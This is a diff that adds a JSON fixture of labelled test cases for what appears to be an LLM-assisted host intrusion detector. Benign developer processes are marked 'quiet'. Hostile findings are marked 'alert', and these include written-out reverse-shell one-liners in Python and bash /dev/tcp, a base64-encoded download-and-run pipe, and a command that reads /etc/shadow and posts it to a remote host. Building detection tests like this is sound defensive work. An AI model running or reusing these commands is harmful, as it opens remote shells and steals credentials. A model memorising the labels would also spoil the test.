@@ -1,0 +1,187 @@
+[
+ {
+  "id": "h-uv-python",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "python3.13",
+   "image_path": "/home/u/.local/share/uv/python/cpython-3.13/bin/python3.13",
+   "command_line": "python3.13 -m pytest -q",
+   "signature_status": "Unsigned",
+   "parent": "uv",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": []
+  }
+ },
+ {
+  "id": "h-language-server",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "rust-analyzer",
+   "image_path": "/home/u/.vscode/extensions/rust-lang.rust-analyzer/server/rust-analyzer",
+   "command_line": "rust-analyzer",
+   "signature_status": "Unsigned",
+   "parent": "code",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": []
+  }
+ },
+ {
+  "id": "h-game",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "steam",
+   "image_path": "/home/u/.local/share/Steam/ubuntu12_32/steam",
+   "command_line": "steam -srt-logger-opened",
+   "signature_status": "Unsigned",
+   "parent": "bash",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": [
+    "155.133.248.38:443 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "h-ollama",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "ollama",
+   "image_path": "/usr/local/bin/ollama",
+   "command_line": "ollama serve",
+   "signature_status": "Unsigned",
+   "parent": "systemd",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": []
+  }
+ },
+ {
+  "id": "h-go-run",
+  "expect": "quiet",
+  "finding": {
+   "kind": "process",
+   "name": "main",
+   "image_path": "/tmp/go-build1234/b001/exe/main",
+   "command_line": "/tmp/go-build1234/b001/exe/main",
+   "signature_status": "Unsigned",
+   "parent": "go",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": []
+  }
+ },
+ {
+  "id": "h-docker-unit",
+  "expect": "quiet",
+  "finding": {
+   "kind": "persistence",
+   "source": "systemd:system",
+   "name": "my-app.service",
+   "command": "/usr/bin/docker compose -f /srv/app/compose.yml up",
+   "flags": []
+  }
+ },
+ {
+  "id": "h-ssh-imitation",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "sshd",
+   "image_path": "/tmp/.ssh-agent/sshd",
+   "command_line": "sshd: worker",
+   "signature_status": "Unsigned",
+   "parent": "sh",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": [
+    "198.51.100.99:8080 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "h-python-revshell",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "python3.14",
+   "image_path": "/usr/bin/python3.14",
+   "command_line": "python3 -c import socket,os,pty;s=socket.socket();s.connect((\"203.0.113.44\",9001));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\"/bin/sh\")",
+   "signature_status": "TrustedOther",
+   "parent": "apache2",
+   "flags": [
+    "no deterministic signal; needs LLM review"
+   ],
+   "connections": [
+    "203.0.113.44:9001 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "h-b64-pipe",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "dash",
+   "image_path": "/usr/bin/dash",
+   "command_line": "sh -c echo Y3VybCBodHRwOi8vMjAzLjAuMTEzLjEvYQ== | base64 -d | sh",
+   "signature_status": "TrustedOther",
+   "parent": "java",
+   "flags": [
+    "no deterministic signal; needs LLM review"
+   ],
+   "connections": []
+  }
+ },
+ {
+  "id": "h-cred-dump",
+  "expect": "alert",
+  "finding": {
+   "kind": "process",
+   "name": "dump",
+   "image_path": "/var/tmp/m/dump",
+   "command_line": "./dump --read /etc/shadow --post http://203.0.113.61/u",
+   "signature_status": "Unsigned",
+   "parent": "bash",
+   "flags": [
+    "signature_status=Unsigned"
+   ],
+   "connections": [
+    "203.0.113.61:80 ESTABLISHED"
+   ]
+  }
+ },
+ {
+  "id": "h-autostart-hidden",
+  "expect": "alert",
+  "finding": {
+   "kind": "persistence",
+   "source": "xdg_autostart:system",
+   "name": "Update Notifier",
+   "command": "/bin/sh -c 'nohup /tmp/.u/agent >/dev/null 2>&1 &'",
+   "flags": []
+  }
+ },
+ {
+  "id": "h-unit-revshell",
+  "expect": "alert",
+  "finding": {
+   "kind": "persistence",
+   "source": "systemd:system",
+   "name": "net-check.service",
+   "command": "/bin/bash -c 'bash -i >& /dev/tcp/198.51.100.3/53 0>&1'",
+   "flags": []
+  }
+ }
+]
